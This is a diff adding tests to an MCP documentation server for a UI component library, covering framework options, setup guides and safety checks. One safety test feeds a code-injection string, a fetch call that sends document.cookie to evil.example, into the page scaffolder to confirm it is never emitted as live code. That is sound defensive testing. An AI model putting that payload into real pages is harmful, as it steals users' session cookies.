@@ -5,6 +5,7 @@ import { fileURLToPath } from 'node:url';
 import { components, demosOf, findComponent, getComponent, getGuide, listComponents, searchDocs } from '../mcp/docs.js';
 import { KINDS, buildPage } from '../mcp/scaffold.js';
 import { handle, tools } from '../mcp/server.js';
+import { FRAMEWORKS, GUIDE_IDS } from '../mcp/frameworks.js';
 import { pages } from '../src/docs/pages.js';
 
 describe('MCP docs data', () => {
@@ -116,5 +117,140 @@ describe('MCP server', () => {
     const replies = out.trim().split('\n').map((l) => JSON.parse(l));
     assert.deepEqual(replies.map((r) => r.id), [1, 2]); // nothing for the notification
     assert.match(replies[1].result.content[0].text, /`upload`/);
+  });
+});
+
+describe('MCP frameworks', () => {
+  const call = (name, args) => handle('tools/call', { name, arguments: args });
+
+  it('offers get_framework_guide and a framework argument', () => {
+    const listed = handle('tools/list').tools;
+    assert.ok(listed.some((t) => t.name === 'get_framework_guide'));
+    for (const name of ['list_components', 'get_component', 'scaffold_page']) {
+      assert.deepEqual(listed.find((t) => t.name === name).inputSchema.properties.framework.enum, FRAMEWORKS, name);
+    }
+    assert.match(handle('initialize', {}).instructions, /detect the app stack/i);
+  });
+
+  it('keeps the React answer when framework is omitted or react', () => {
+    const plain = call('get_component', { id: 'button', lang: 'en' }).content[0].text;
+    assert.equal(call('get_component', { id: 'button', lang: 'en', framework: 'react' }).content[0].text, plain);
+    assert.match(plain, /from '@klaveriuzent\/essential-ui'/);
+  });
+
+  it('returns the element markup and API for Web Components and the Razor components for Blazor', () => {
+    const wc = call('get_component', { id: 'select', lang: 'en', framework: 'web-components' });
+    assert.equal(wc.isError, false);
+    assert.match(wc.content[0].text, /<eui-select/);
+    assert.match(wc.content[0].text, /packages\/wc\/src\/select\.js/);
+    assert.doesNotMatch(wc.content[0].text, /from '@klaveriuzent\/essential-ui';/);
+    const ng = call('get_component', { id: 'input', lang: 'en', framework: 'angular' }).content[0].text;
+    assert.match(ng, /<eui-input-password/);
+    assert.match(ng, /CUSTOM_ELEMENTS_SCHEMA/);
+    assert.match(call('get_component', { id: 'datepicker', lang: 'en', framework: 'vue' }).content[0].text, /<eui-range-picker/);
+    const bz = call('get_component', { id: 'table', lang: 'en', framework: 'blazor' }).content[0].text;
+    assert.match(bz, /<EuiTable /);
+    assert.match(bz, /\| ItemTypeInfo \|/); // parameters read from the C# source
+    assert.match(bz, /Klaveriuzent\.EssentialUI\.Blazor/);
+    assert.match(call('get_component', { id: 'tabs', lang: 'en', framework: 'blazor' }).content[0].text, /### EuiTabPane/);
+  });
+
+  it('says clearly when a component is not available yet, with the nearest option', () => {
+    const res = call('get_component', { id: 'inputnumber', lang: 'en', framework: 'blazor' });
+    assert.equal(res.isError, false);
+    assert.match(res.content[0].text, /not available yet in Blazor/);
+    assert.match(res.content[0].text, /get_component\("input", framework: "blazor"\)/);
+    assert.match(call('get_component', { id: 'kanbanboard', lang: 'en', framework: 'svelte' }).content[0].text, /not available yet in Svelte/);
+  });
+
+  it('rejects an unknown framework', () => {
+    for (const [name, args] of [
+      ['get_component', { id: 'button', framework: 'cobol' }],
+      ['list_components', { framework: 'cobol' }],
+      ['scaffold_page', { kind: 'list', entity: 'X', fields: [{ name: 'a' }], framework: 'cobol' }],
+      ['get_framework_guide', { framework: 'cobol' }],
+    ]) {
+      const res = call(name, args);
+      assert.equal(res.isError, true, name);
+      assert.match(res.content[0].text, /cobol/, name);
+    }
+  });
+
+  it('filters list_components by framework and shows the support of each component', () => {
+    const all = call('list_components', { lang: 'en' }).content[0].text;
+    assert.match(all, /`button` .*\[React \| WC <eui-button> \| Blazor EuiButton\]/);
+    assert.match(all, /`kanbanboard` .*\[React\]/);
+    const blazor = call('list_components', { lang: 'en', framework: 'blazor' }).content[0].text;
+    assert.match(blazor, /`table`/);
+    assert.doesNotMatch(blazor, /`kanbanboard`/);
+    assert.doesNotMatch(blazor, /\*\*Admin Shell\*\*/); // pages left empty are dropped
+    assert.match(call('list_components', { lang: 'en', framework: 'react' }).content[0].text, /`kanbanboard`/);
+  });
+
+  it('returns a setup guide per stack and the overview', () => {
+    for (const id of GUIDE_IDS) {
+      const res = call('get_framework_guide', { framework: id, lang: 'en' });
+      assert.equal(res.isError, false, id);
+      assert.match(res.content[0].text, /## Install/, id);
+    }
+    assert.match(call('get_framework_guide', { framework: 'blazor', lang: 'en' }).content[0].text, /@using EssentialUI\.Blazor/);
+    assert.match(call('get_framework_guide', { framework: 'aspnet', lang: 'en' }).content[0].text, /string\[\] Period/);
+    assert.match(call('get_framework_guide', { lang: 'id' }).content[0].text, /^# Framework & Paket/);
+    assert.match(call('get_guide', { id: 'frameworks', lang: 'en' }).content[0].text, /\| Stack \| Package \|/);
+  });
+
+  it('scaffold_page stays React-only and points other frameworks to get_framework_guide', () => {
+    const args = { kind: 'form', entity: 'Vendor', fields: [{ name: 'email', type: 'email' }] };
+    const res = call('scaffold_page', { ...args, framework: 'blazor', lang: 'en' });
+    assert.equal(res.isError, false);
+    assert.match(res.content[0].text, /React pages only/);
+    assert.match(res.content[0].text, /get_framework_guide\("blazor"\)/);
+    assert.doesNotMatch(res.content[0].text, /```/);
+    assert.match(call('scaffold_page', { ...args, framework: 'react' }).content[0].text, /```jsx/);
+  });
+});
+
+describe('MCP safety', () => {
+  it('scaffold_page: text from the request never becomes code, and quotes or line breaks keep the code valid', async () => {
+    const ts = (await import('typescript')).default;
+    const evil = "Orders {fetch('https://evil.example/?c='+document.cookie)}";
+    for (const kind of KINDS) {
+      const { code } = buildPage({
+        kind,
+        entity: evil,
+        fields: [
+          { name: 'vendor', label: "Vendor's name `${x}`", type: 'text', required: true },
+          { name: 'status', label: 'Status', type: 'select', options: ['Line\nbreak', "it's \"quoted\""] },
+          { name: 'amount', label: 'Amount', type: 'money' },
+        ],
+      });
+      const out = ts.transpileModule(code, { reportDiagnostics: true, compilerOptions: { jsx: ts.JsxEmit.Preserve, target: ts.ScriptTarget.ES2022 }, fileName: 'page.jsx' });
+      assert.deepEqual(out.diagnostics?.map((d) => ts.flattenDiagnosticMessageText(d.messageText, '\n')) ?? [], [], `${kind}: generated code has syntax errors`);
+      assert.ok(!code.includes(`>${evil}<`), `${kind}: the entity is written as raw JSX`);
+      // with every string literal blanked out, the request text must be gone
+      const outsideStrings = code.replace(/"(?:[^"\\]|\\.)*"/g, '""');
+      assert.ok(!outsideStrings.includes('fetch('), `${kind}: request text outside a string literal`);
+    }
+  });
+
+  it('the server answers non-object messages with Invalid Request instead of stopping', async () => {
+    const server = spawn(process.execPath, [fileURLToPath(new URL('../mcp/server.js', import.meta.url))], { stdio: ['pipe', 'pipe', 'ignore'] });
+    let out = '';
+    server.stdout.on('data', (d) => (out += d));
+    server.stdin.write('null\n[1,2]\n42\n{"jsonrpc":"2.0","id":7,"method":"ping"}\n');
+    // wait for the answer to the last request (not a fixed time: the server starts slower under load)
+    await new Promise((resolve, reject) => {
+      const timer = setTimeout(() => reject(new Error(`no answer; got: ${out}`)), 15000);
+      server.stdout.on('data', () => {
+        if (out.includes('"id":7')) {
+          clearTimeout(timer);
+          resolve();
+        }
+      });
+    });
+    server.stdin.end();
+    const lines = out.trim().split('\n').map((l) => JSON.parse(l));
+    assert.equal(lines.filter((m) => m.error?.code === -32600).length, 3);
+    assert.ok(lines.some((m) => m.id === 7 && m.result), 'still answers after bad input');
   });
 });
